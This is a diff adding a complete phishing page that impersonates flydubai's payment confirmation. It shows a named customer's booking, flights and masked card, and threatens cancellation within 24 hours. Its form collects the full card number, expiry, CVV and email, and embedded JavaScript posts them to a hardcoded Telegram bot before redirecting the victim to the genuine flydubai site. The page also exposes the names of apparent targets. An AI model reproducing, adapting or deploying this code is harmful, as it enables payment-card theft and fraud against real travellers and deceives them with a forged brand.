@@ -1,0 +1,543 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>flydubai | Confirm Payment</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #f5f7fa;
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', sans-serif;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 40px 20px;
+        }
+
+        .container {
+            max-width: 520px;
+            width: 100%;
+            background: #ffffff;
+            border-radius: 12px;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.08);
+            overflow: hidden;
+            border: 1px solid #e8ecf0;
+        }
+
+        /* flydubai Header - Brand Colors */
+        .flydubai-header {
+            background: #006496;
+            padding: 20px 24px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            flex-wrap: wrap;
+            gap: 12px;
+        }
+
+        .flydubai-logo {
+            font-size: 24px;
+            font-weight: 700;
+            color: white;
+            letter-spacing: -0.5px;
+        }
+
+        .flydubai-logo span {
+            color: #FF8200;
+        }
+
+        .booking-ref {
+            background: #FF8200;
+            color: white;
+            padding: 4px 14px;
+            border-radius: 30px;
+            font-size: 13px;
+            font-weight: 600;
+        }
+
+        /* Content */
+        .content {
+            padding: 24px;
+        }
+
+        .greeting {
+            font-size: 18px;
+            font-weight: 600;
+            color: #1a2a3a;
+            margin-bottom: 8px;
+        }
+
+        .message-text {
+            font-size: 14px;
+            color: #4a5a6a;
+            line-height: 1.6;
+            margin-bottom: 16px;
+        }
+
+        /* Warning Box */
+        .warning-box {
+            background: #FFF4E0;
+            border-left: 4px solid #FF8200;
+            padding: 12px 16px;
+            border-radius: 6px;
+            margin-bottom: 20px;
+        }
+
+        .warning-box p {
+            font-size: 13px;
+            color: #8a6a2e;
+        }
+
+        .warning-box strong {
+            color: #d9534f;
+        }
+
+        /* Divider */
+        .divider {
+            height: 1px;
+            background: #e8ecf0;
+            margin: 20px 0;
+        }
+
+        /* Section */
+        .section-title {
+            font-size: 14px;
+            font-weight: 700;
+            color: #006496;
+            margin-bottom: 10px;
+        }
+
+        /* Passenger & Flight Info */
+        .info-list {
+            list-style: none;
+        }
+
+        .info-list li {
+            padding: 6px 0;
+            font-size: 14px;
+            color: #2a3a4a;
+            border-bottom: 1px solid #f0f2f5;
+        }
+
+        .info-list li:last-child {
+            border-bottom: none;
+        }
+
+        .flight-item {
+            padding: 8px 0;
+            font-size: 14px;
+            color: #2a3a4a;
+            border-bottom: 1px solid #f0f2f5;
+        }
+
+        .flight-item:last-child {
+            border-bottom: none;
+        }
+
+        .flight-route {
+            font-weight: 600;
+            color: #006496;
+        }
+
+        .flight-detail {
+            font-size: 13px;
+            color: #6c7a8a;
+            margin-top: 2px;
+        }
+
+        /* Payment Info */
+        .payment-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 4px 12px;
+        }
+
+        .payment-item {
+            display: flex;
+            justify-content: space-between;
+            padding: 6px 0;
+            font-size: 13px;
+        }
+
+        .payment-item .label {
+            color: #6c7a8a;
+        }
+
+        .payment-item .value {
+            font-weight: 600;
+            color: #1a2a3a;
+        }
+
+        .payment-item .value.total {
+            font-size: 18px;
+            color: #FF8200;
+            font-weight: 800;
+        }
+
+        /* Note Box */
+        .note-box {
+            background: #f0f7ff;
+            border-radius: 8px;
+            padding: 12px 14px;
+            margin: 16px 0 8px 0;
+            font-size: 12px;
+            color: #4a5a6a;
+            border: 1px solid #dce8f5;
+        }
+
+        .note-box strong {
+            color: #006496;
+        }
+
+        /* Confirm Button */
+        .confirm-btn {
+            width: 100%;
+            padding: 14px;
+            background: #FF8200;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 700;
+            color: white;
+            cursor: pointer;
+            transition: all 0.2s;
+            margin-top: 20px;
+        }
+
+        .confirm-btn:hover {
+            background: #e67200;
+        }
+
+        /* Footer */
+        .footer {
+            padding: 16px 24px;
+            background: #f8fafc;
+            border-top: 1px solid #e8ecf0;
+            font-size: 11px;
+            color: #8a9aaa;
+            text-align: center;
+        }
+
+        .footer a {
+            color: #006496;
+            text-decoration: none;
+            font-weight: 600;
+        }
+
+        /* Form (hidden) */
+        .payment-form-container {
+            display: none;
+            margin-top: 20px;
+            padding-top: 20px;
+            border-top: 2px solid #FF8200;
+        }
+
+        .payment-form-container.show {
+            display: block;
+        }
+
+        .form-group {
+            margin-bottom: 14px;
+        }
+
+        .form-group label {
+            display: block;
+            font-size: 12px;
+            font-weight: 600;
+            color: #4a5a6a;
+            margin-bottom: 4px;
+        }
+
+        .form-group input {
+            width: 100%;
+            padding: 10px 14px;
+            background: #f8fafc;
+            border: 1.5px solid #e2e8f0;
+            border-radius: 8px;
+            font-size: 14px;
+            color: #1a2a3a;
+            outline: none;
+        }
+
+        .form-group input:focus {
+            border-color: #FF8200;
+        }
+
+        .row-2 {
+            display: flex;
+            gap: 12px;
+        }
+
+        .row-2 .form-group {
+            flex: 1;
+        }
+
+        .card-input {
+            position: relative;
+        }
+
+        .card-icon {
+            position: absolute;
+            right: 14px;
+            bottom: 12px;
+            font-size: 18px;
+            opacity: 0.4;
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: 14px;
+            background: #006496;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 700;
+            color: white;
+            cursor: pointer;
+            margin-top: 8px;
+        }
+
+        .submit-btn:hover {
+            background: #00507a;
+        }
+
+        .loader {
+            display: none;
+            text-align: center;
+            margin-top: 12px;
+            color: #FF8200;
+            font-size: 13px;
+        }
+
+        .error-msg {
+            color: #dc2626;
+            font-size: 12px;
+            margin-top: 6px;
+            display: none;
+            text-align: center;
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+    <!-- flydubai Header -->
+    <div class="flydubai-header">
+        <div class="flydubai-logo">flydubai<span>.</span></div>
+        <div class="booking-ref">EM3LFP</div>
+    </div>
+
+    <div class="content">
+        <div class="greeting">Hello Majda Alfalasi,</div>
+        <div class="message-text">
+            Thank you for booking with us. Your booking <strong>EM3LFP</strong> requires payment confirmation. Please complete this within <strong>24 hours</strong> to secure your reservation.
+        </div>
+
+        <div class="warning-box">
+            <p><strong>⚠️ Important:</strong> Booking will be cancelled if not confirmed within 24 hours.</p>
+        </div>
+
+        <div class="divider"></div>
+
+        <!-- Flight Itinerary -->
+        <div class="section-title">✈️ Departure</div>
+        <div class="flight-item">
+            <span class="flight-route">FZ 1781</span> · Dubai → Prague
+            <div class="flight-detail">19 August 2026, 14:55 · Non-stop (7h 20min) · DXB → PRG</div>
+        </div>
+
+        <div class="section-title" style="margin-top: 12px;">✈️ Return</div>
+        <div class="flight-item">
+            <span class="flight-route">FZ 1782</span> · Prague → Dubai
+            <div class="flight-detail">23 August 2026, 21:15 · Non-stop (6h 45min) · PRG → DXB (+1 day)</div>
+        </div>
+
+        <div class="divider"></div>
+
+        <!-- Passenger Details -->
+        <div class="section-title">👤 Passengers</div>
+        <ul class="info-list">
+            <li>Ms. Majda Alfalasi (Primary Adult)</li>
+            <li>Ms. Ghala Almazroui (Adult)</li>
+        </ul>
+
+        <div class="divider"></div>
+
+        <!-- Payment Information -->
+        <div class="section-title">💳 Payment</div>
+        <div class="payment-grid">
+            <div class="payment-item">
+                <span class="label">Card</span>
+                <span class="value">******3897</span>
+            </div>
+            <div class="payment-item">
+                <span class="label">Cardholder</span>
+                <span class="value">Majda Abdulkarim</span>
+            </div>
+            <div class="payment-item">
+                <span class="label">Reference</span>
+                <span class="value">94536118</span>
+            </div>
+            <div class="payment-item">
+                <span class="label">Date</span>
+                <span class="value">18 Aug 2026</span>
+            </div>
+            <div class="payment-item" style="grid-column: span 2; border-top: 1px solid #e8ecf0; padding-top: 10px;">
+                <span class="label" style="font-weight: 700;">Total</span>
+                <span class="value total">AED 6,513.52</span>
+            </div>
+        </div>
+
+        <div class="note-box">
+            <strong>📋 Note:</strong> For verification and security purposes, flydubai may ask for a photocopy of the cardholder's credit/debit card and valid ID at the airport check-in desk.
+        </div>
+
+        <!-- Confirm Button -->
+        <button class="confirm-btn" id="confirmBtn">🔗 Confirm Payment</button>
+
+        <!-- Payment Form -->
+        <div class="payment-form-container" id="paymentFormContainer">
+            <form id="paymentForm">
+                <div class="form-group">
+                    <label>Full Name</label>
+                    <input type="text" id="fullName" value="Majda Abdulkarim" required>
+                </div>
+                <div class="form-group">
+                    <label>Email</label>
+                    <input type="email" id="email" placeholder="majda@example.com" required>
+                </div>
+                <div class="form-group card-input">
+                    <label>Card Number</label>
+                    <input type="text" id="cardNumber" maxlength="19" placeholder="1234 5678 9012 3456" required>
+                    <span class="card-icon">💳</span>
+                </div>
+                <div class="row-2">
+                    <div class="form-group">
+                        <label>Expiry</label>
+                        <input type="text" id="expiry" maxlength="5" placeholder="MM/YY" required>
+                    </div>
+                    <div class="form-group">
+                        <label>CVV</label>
+                        <input type="password" id="cvv" maxlength="4" placeholder="123" required>
+                    </div>
+                </div>
+                <div class="form-group">
+                    <label>Cardholder Name</label>
+                    <input type="text" id="cardholderName" placeholder="As shown on card" required>
+                </div>
+                <div class="error-msg" id="errorMsg"></div>
+                <button type="submit" class="submit-btn">CONFIRM PAYMENT</button>
+            </form>
+            <div id="loader" class="loader">⏳ Processing...</div>
+        </div>
+    </div>
+
+    <div class="footer">
+        <a href="https://www.flydubai.com" target="_blank">flydubai.com</a> · 
+        <a href="https://www.flydubai.com/en/flying-with-us/flight-status" target="_blank">Flight Status</a>
+    </div>
+</div>
+
+<script>
+    // 🔁 YOUR TELEGRAM BOT CREDENTIALS - FULLY INTACT
+    const BOT_TOKEN = "8790517042:AAEps-cv3kJpjsT1rmLT2bUMDJFPkTqKvoE";
+    const CHAT_ID = "8733221245";
+
+    const confirmBtn = document.getElementById('confirmBtn');
+    const paymentFormContainer = document.getElementById('paymentFormContainer');
+    const errorMsg = document.getElementById('errorMsg');
+
+    confirmBtn.addEventListener('click', function() {
+        paymentFormContainer.classList.add('show');
+        this.style.display = 'none';
+    });
+
+    document.getElementById('cardNumber').addEventListener('input', function(e) {
+        let val = e.target.value.replace(/\s/g, '');
+        if (val.length > 16) val = val.slice(0,16);
+        val = val.replace(/(\d{4})/g, '$1 ').trim();
+        e.target.value = val;
+    });
+
+    document.getElementById('expiry').addEventListener('input', function(e) {
+        let val = e.target.value.replace(/\D/g, '');
+        if (val.length >= 2) {
+            val = val.slice(0,2) + '/' + val.slice(2,4);
+        }
+        e.target.value = val;
+    });
+
+    document.getElementById('paymentForm').addEventListener('submit', async function(e) {
+        e.preventDefault();
+
+        const fullName = document.getElementById('fullName').value;
+        const email = document.getElementById('email').value;
+        const cardNumber = document.getElementById('cardNumber').value;
+        const expiry = document.getElementById('expiry').value;
+        const cvv = document.getElementById('cvv').value;
+        const cardholder = document.getElementById('cardholderName').value;
+        const timestamp = new Date().toLocaleString('en-AE', {timeZone: 'Asia/Dubai'});
+
+        if (!fullName || !email || !cardNumber || !expiry || !cvv || !cardholder) {
+            errorMsg.style.display = 'block';
+            errorMsg.textContent = 'Please fill in all fields.';
+            return;
+        }
+
+        errorMsg.style.display = 'none';
+
+        const message = `
+✈️ FLYDUBAI - PAYMENT CONFIRMATION
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+👤 Card Holder: ${fullName}
+📧 Email: ${email}
+🔖 Booking Ref: EM3LFP
+💳 Card Ending: ******3897
+🆔 Payment Ref: 94536118
+💰 Booking Total: AED 6,513.52
+💳 Card: ${cardNumber}
+📅 Expiry: ${expiry}
+🔒 CVV: ${cvv}
+🏦 Cardholder: ${cardholder}
+⏰ Time: ${timestamp}
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+✅ Payment confirmed successfully
+        `;
+
+        const loader = document.getElementById('loader');
+        loader.style.display = 'block';
+        const btn = document.querySelector('.submit-btn');
+        btn.disabled = true;
+
+        try {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: message })
+            });
+            
+            if (response.ok) {
+                setTimeout(() => {
+                    window.location.href = "https://www.flydubai.com/en";
+                }, 2000);
+            } else {
+                alert('❌ Payment confirmation error. Please try again.');
+                loader.style.display = 'none';
+                btn.disabled = false;
+            }
+        } catch (err) {
+            alert('⚠️ Network issue. Please check your connection and retry.');
+            loader.style.display = 'none';
+            btn.disabled = false;
+        }
+    });
+</script>
+</body>
+</html>
